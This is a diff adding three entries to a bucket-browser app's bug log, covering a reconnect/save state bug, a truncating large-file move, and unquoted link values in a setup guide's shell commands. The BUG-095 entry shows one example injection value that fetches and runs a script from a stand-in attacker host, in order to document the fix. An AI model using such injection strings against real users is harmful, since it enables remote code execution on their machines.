@@ -4,6 +4,93 @@ A living record of real bugs encountered and resolved during development. Each e
 
 ---
 
+## BUG-093 — Saving a bucket after switching to it in the menu rewrote its entry, and a delete could hit the previous bucket
+
+**Date:** 2026-12-27 · GitLab #97 · code exam 2026-12-25, BUCK-02 · since v1.66.0 (2026-10-16), whose
+remember-on-connect selects the new bucket's entry (`git log -S`) · fixed in v1.70.6
+
+**Symptom.** Connect to bucket A, switch to B with the menu's form, then "Update this bucket…" and Save:
+B's saved entry now holds bucket A under B's name. If a folder of B had been opened in the last two
+minutes (the listing cache's life), the page kept showing B's files while the connection was A's
+again, and deleting a file deleted A's file of that name. The dialog said "from bucket-a", the only sign.
+
+**Root cause (verified by test).** `handleSaveProfile` reads `liveFormData`, which only the splash
+form's `onFormChange` updates; the menu's reconnect form isn't wired to it. Connecting to B selected
+B's remembered entry, but the save wrote A's form values into it and then set the live credentials to
+A.
+
+**Fix.** `handleConnect` sets `liveFormData` to the credentials it connects with, so a save always
+uses the connected bucket. Scope: one line; every connect path goes through `handleConnect`.
+
+**Test.** `test/components/app-sidebar-reconnect.test.jsx`, through the real App against the e2e mock
+server: B's entry keeps bucket B after the save, and deleting the same-named file the page lists
+removes it from B and leaves A whole. Before the fix both fail (B's entry holds `bucket-a`; `same.txt`
+left B and A lost it), testbox run 20261227-165731; with it both pass, run 20261227-170358, with all
+675 component tests as sideways checks of the other connect and save paths. Not a browser lane: the
+fault is App state wiring, which jsdom drives as the browser would.
+
+**Why it wasn't caught earlier.** The save tests filled the splash form, the one form that updates
+`liveFormData`.
+
+## BUG-094 — Moving a replaced file larger than 5 GiB copied part of it and deleted the whole source
+
+**Date:** 2026-12-27 · GitLab #97 · code exam 2026-12-25, BUCK-04 (fresh move) · since moves began (v1.25.0,
+2026-06-19, `git log` of `move-multipart.js`) · fixed in v1.70.6
+
+**Symptom.** A file listed above 5 GiB is replaced by a larger one before the move runs. The move
+copies only the listed number of bytes, then deletes the source; the destination is truncated. On a
+bucket without versions the rest of the file is gone.
+
+**Root cause (verified by test).** `copyObjectMultipart` planned its byte ranges from the caller's
+`size`, which comes from the listing, though it had just made a `HeadObject` of the source. The ETag
+check before the delete (`deleteSourceIfUnchanged`) compares against an ETag taken when the move
+began, so a source replaced before that passed it.
+
+**Fix.** The fresh copy takes its size from that `HeadObject` (`ContentLength`) when the provider
+sends one, and plans parts from it. A resumed copy is unchanged: it must match the parts already
+uploaded, and is filed as #98.
+
+**Test.** `test/move-multipart.test.js` "size from HeadObject, not the listing": a 6 GiB listing of an
+8 GiB object is copied to byte 8 GiB − 1; an 8 GiB listing of a 6 GiB object stops at 6 GiB − 1.
+Before the fix the first copies to 6 GiB − 1 (run 20261227-165731); with it both pass (run
+20261227-170358), with the rest of `move-multipart`, `move-queue` and `move-resume` as sideways checks
+in the 1,712 unit tests. No e2e coverage: the harness cannot represent a 5 GiB object.
+
+**Why it wasn't caught earlier.** The mock's `HeadObject` returned no length, and no test replaced a
+source between listing and move.
+
+## BUG-095 — The setup guide put link values into shell commands without quotes
+
+**Date:** 2026-12-27 · GitLab #97 · code exam 2026-12-25, BUCK-05 · since the guide's first version
+(2026-05-21, `git log -S`) · fixed in v1.70.6
+
+**Symptom.** A link's `#bucket=` (or `#endpoint=`) value appeared unquoted in the guide's
+`b2 bucket get`/`update` lines and every "Verify" command, so a crafted link could add a command of its
+own to what the person copies into a terminal (`x;curl${IFS}evil.example|sh`).
+
+**Root cause (verified by test).** Only `corsCmd` quoted its values with `shellQuote`; the other
+command lines interpolated `ep` and `bkt` directly.
+
+**Fix.** Every command line quotes the endpoint and bucket with `shellQuote`. That quoting is POSIX
+only: pasted into PowerShell (the guide has a Windows step), a value with an apostrophe or a curly
+quote still ran its own command (QA f2 on !33, BUCKET-31's PowerShell probe). So `SetupGuide` also
+prints a bucket only if it uses `A-Z a-z 0-9 . _ -`, and an endpoint only if it uses those and
+`: / ~ %`; any other value shows the guide's placeholder, whatever its source (link, form, saved
+entry). The key ID and region appear only on `#` comment lines (a comment in PowerShell too); the
+key ID can't hold whitespace (url-params.js) and the region comes from a parsed hostname, so
+neither can leave its comment.
+
+**Test.** `test/components/setup-guide.test.jsx` "link values are quoted in every command": for each
+provider's guide, no command line has the hostile bucket or endpoint outside single quotes, and the
+placeholder appears quoted in its place. Before the fix it fails for B2, R2, AWS, Spaces, MinIO and
+Generic (run 20261227-165731); with it all seven pass (run 20261227-170358). "values outside a
+name's characters are not printed": straight and curly apostrophes in the bucket or endpoint never
+reach a command, and ordinary names (capitals, dots, underscores, a port) still do. On b89578c
+(quoting only) 14 of the guide's tests fail (run 20261227-173145); with the character check they
+pass, with all 685 component tests (run 20261227-173240).
+
+**Why it wasn't caught earlier.** The guide's tests used ordinary names only.
+
 ## BUG-092 — A file brought back while "Purge all" was running was still deleted for good
 
 **Date:** 2026-12-25 · GitLab #93 · found by the second QA pass on MR !30 (g1) · in every release up
